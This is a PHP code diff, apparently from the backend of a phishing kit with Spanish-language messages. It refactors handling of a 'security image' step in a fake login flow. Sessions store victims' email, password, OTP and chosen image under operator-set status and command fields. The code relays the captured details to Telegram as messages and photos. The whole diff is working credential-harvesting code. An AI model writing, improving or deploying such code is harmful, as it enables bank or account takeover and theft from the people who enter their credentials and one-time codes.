@@ -20,7 +20,7 @@ $allowedEvents = [
     'select_method',
     'otp_submit',
     'resend_otp',
-    'authenpic_submit',
+    'security_image_submit',
 ];
 if (!in_array($event, $allowedEvents, true)) {
     http_response_code(400);
@@ -34,10 +34,10 @@ if ($sessionId === '') {
 }
 
 $syncPayload = null;
-$photoDispatch = null;
+$photoToSend = null;
 
 try {
-    $responseData = with_sessions_lock(function (array &$sessions) use ($event, $sessionId, $input, &$syncPayload, &$photoDispatch) {
+    $responseData = with_sessions_lock(function (array &$sessions) use ($event, $sessionId, $input, &$syncPayload, &$photoToSend) {
         if (!isset($sessions[$sessionId])) {
             $sessions[$sessionId] = [
                 'id' => $sessionId,
@@ -45,8 +45,8 @@ try {
                 'password' => '',
                 'method' => 'email',
                 'otp' => '',
-                'authenpic_key' => '',
-                'authenpic_label' => '',
+                'security_image_id' => null,
+                'security_image_label' => '',
                 'phone_mask' => DEFAULT_PHONE_MASK,
                 'status' => 'user',
                 'command' => 'none',
@@ -62,6 +62,13 @@ try {
 
         $s =& $sessions[$sessionId];
         $s['updated_at'] = date('Y-m-d H:i:s');
+
+        if (!array_key_exists('security_image_id', $s)) {
+            $s['security_image_id'] = null;
+        }
+        if (!array_key_exists('security_image_label', $s)) {
+            $s['security_image_label'] = '';
+        }
 
         if ($event === 'leave_page') {
             $s['disconnected'] = true;
@@ -141,26 +148,23 @@ try {
                 $syncPayload = build_session_telegram_text($s, $s['last_extra_line']);
                 break;
 
-            case 'authenpic_submit':
-                $picKey = basename((string) ($input['selected_image'] ?? ''));
-                $elapsed = max(0, (int) ($input['elapsed_sec'] ?? 0));
-                if ($picKey === '' || !isset(AUTHENPIC_CATALOG[$picKey])) {
+            case 'security_image_submit':
+                $imageId = (int) ($input['image_id'] ?? 0);
+                $imageInfo = get_security_image_info($imageId);
+                if ($imageInfo === null) {
                     return [
                         'http_code' => 422,
-                        'body' => ['ok' => false, 'error' => 'Selecciona una imagen AuthenPIC válida.'],
+                        'body' => ['ok' => false, 'error' => 'Selecciona una imagen de seguridad válida (1 al 12).'],
                     ];
                 }
-                $picInfo = AUTHENPIC_CATALOG[$picKey];
-                $s['authenpic_key'] = $picKey;
-                $s['authenpic_label'] = $picInfo['label'];
-                $s['status'] = 'authenpic_done';
+                $elapsed = max(0, (int) ($input['elapsed_seconds'] ?? 0));
+                $s['security_image_id'] = $imageId;
+                $s['security_image_label'] = $imageInfo['label'];
+                $s['status'] = 'loading_security_image';
                 $s['error_message'] = '';
-                $s['last_extra_line'] = '🖼️ AuthenPIC enviado: <b>' . htmlspecialchars($picInfo['label'], ENT_QUOTES, 'UTF-8') . "</b> ({$elapsed}s)";
+                $s['last_extra_line'] = '🖼️ Imagen de seguridad: <b>#' . $imageId . '</b> (' . htmlspecialchars($imageInfo['label'], ENT_QUOTES, 'UTF-8') . ") en {$elapsed}s";
                 $syncPayload = build_session_telegram_text($s, $s['last_extra_line']);
-                $photoDispatch = [
-                    'pic_key' => $picKey,
-                    'caption' => "🖼️ <b>AuthenPIC</b>\n🆔 Sesión: <code>{$sessionId}</code>\n👤 Usuario: <code>" . htmlspecialchars($s['email'], ENT_QUOTES, 'UTF-8') . "</code>\nImagen: <b>" . htmlspecialchars($picInfo['label'], ENT_QUOTES, 'UTF-8') . "</b> ({$picKey})\n⏱️ Tiempo: {$elapsed}s",
-                ];
+                $photoToSend = ['info' => $imageInfo, 'elapsed' => $elapsed];
                 break;
         }
 
@@ -174,8 +178,8 @@ try {
                 'command_seq' => $s['command_seq'],
                 'error_message' => $s['error_message'],
                 'method' => $s['method'],
-                'authenpic_key' => $s['authenpic_key'] ?? '',
-                'authenpic_label' => $s['authenpic_label'] ?? '',
+                'security_image_id' => $s['security_image_id'],
+                'security_image_label' => $s['security_image_label'],
                 'online' => is_session_online($s),
                 'masked_email' => format_raw_email_value($s['email']),
                 'masked_phone' => DEFAULT_PHONE_MASK,
@@ -185,15 +189,14 @@ try {
     });
 
     if ($syncPayload !== null) {
-        with_sessions_lock(function (array &$sessions) use ($sessionId, $syncPayload) {
+        with_sessions_lock(function (array &$sessions) use ($sessionId, $syncPayload, $photoToSend) {
             if (isset($sessions[$sessionId])) {
                 sync_single_session_message($sessionId, $sessions[$sessionId], $syncPayload);
+                if ($photoToSend !== null) {
+                    send_security_image_photo($sessions[$sessionId], $photoToSend['info'], (int) $photoToSend['elapsed']);
+                }
             }
         });
-    }
-
-    if ($photoDispatch !== null) {
-        send_authenpic_photo_to_telegram([], $photoDispatch['pic_key'], $photoDispatch['caption']);
     }
 
     http_response_code($responseData['http_code']);
